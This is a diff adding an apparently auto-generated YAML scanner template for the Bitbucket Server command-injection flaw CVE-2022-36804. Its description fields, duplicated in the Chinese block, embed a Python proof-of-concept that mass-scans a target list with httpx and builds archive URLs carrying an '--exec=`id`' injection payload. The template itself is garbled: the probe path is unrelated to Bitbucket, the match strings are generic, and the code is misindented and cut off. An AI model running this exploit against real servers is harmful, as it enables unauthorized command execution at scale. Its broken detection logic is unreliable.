@@ -1,0 +1,129 @@
+Id:
+VulnIde: 'vuln-Tss-6399'
+Name: 'Bitbucket Server and Data Center 远程命令执行漏洞（CVE-2022-36804）'
+CVEId: 'CVE-2022-36804'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/in/milan-jovic-sec/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Bitbucket Server and Data Center 远程命令执行漏洞（CVE-2022-36804）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2022-36804-PQ
+  import os
+  import argparse
+  import requests
+  # Read the input arguments
+  parser = argparse.ArgumentParser()
+  parser.add_argument("-t", "--targets", help="Targets file", required=True)
+  args = parser.parse_args()
+  # Get the URLs
+  os.system(f"cat {args.targets} | httpx -follow-redirects -title -path /repos?visibility=public -match-string 'repository-container' -threads 9500 | grep Bitbucket |awk '{{print $1}}' > urls.txt")
+  # Read URLs
+  with open("urls.txt", "r") as f:
+      urls = f.read().splitlines()
+  # Process URLs
+  for url in urls:
+      # Remove /repos?visibility=public
+      base_url = url.replace("/repos?visibility=public", "")
+      # Get the project URL
+      project_url = f"{base_url}{requests.get(base_url).text.split('/projects/')[1].split('/browse')[0]}/browse"
+      # Get the archive URL
+      archive_url = f"/rest/api/latest{requests.get(project_url).text.split('/projects/')[1].split('/browse')[0]}/archive?filename=kiE0h&at=kiE0h&path=kiE0h&prefix=ax%00--exec=%60id%60%00--remote=origin"
+          # Print the archive URL
+          print(f"{base_url}{archive_url}")
+  # CVE-2022-36804-POC 🕷️
+  Bitbucket CVE-2022-36804 unauthenticated remote command execution
+  ## Exploitation
+  Find
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-13301）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=113301
+  https://github.com/kljunowsky/CVE-2022-36804-POC
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Bitbucket Server and Data Center 远程命令执行漏洞（CVE-2022-36804）
+    Description: |
+      【语料描述】Bitbucket Server and Data Center 远程命令执行漏洞（CVE-2022-36804）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2022-36804-PQ
+      import os
+      import argparse
+      import requests
+      # Read the input arguments
+      parser = argparse.ArgumentParser()
+      parser.add_argument("-t", "--targets", help="Targets file", required=True)
+      args = parser.parse_args()
+      # Get the URLs
+      os.system(f"cat {args.targets} | httpx -follow-redirects -title -path /repos?visibility=public -match-string 'repository-container' -threads 9500 | grep Bitbucket |awk '{{print $1}}' > urls.txt")
+      # Read URLs
+      with open("urls.txt", "r") as f:
+          urls = f.read().splitlines()
+      # Process URLs
+      for url in urls:
+          # Remove /repos?visibility=public
+          base_url = url.replace("/repos?visibility=public", "")
+          # Get the project URL
+          project_url = f"{base_url}{requests.get(base_url).text.split('/projects/')[1].split('/browse')[0]}/browse"
+          # Get the archive URL
+          archive_url = f"/rest/api/latest{requests.get(project_url).text.split('/projects/')[1].split('/browse')[0]}/archive?filename=kiE0h&at=kiE0h&path=kiE0h&prefix=ax%00--exec=%60id%60%00--remote=origin"
+              # Print the archive URL
+              print(f"{base_url}{archive_url}")
+      # CVE-2022-36804-POC 🕷️
+      Bitbucket CVE-2022-36804 unauthenticated remote command execution
+      ## Exploitation
+      Find
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-13301）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-13301)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-13301). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
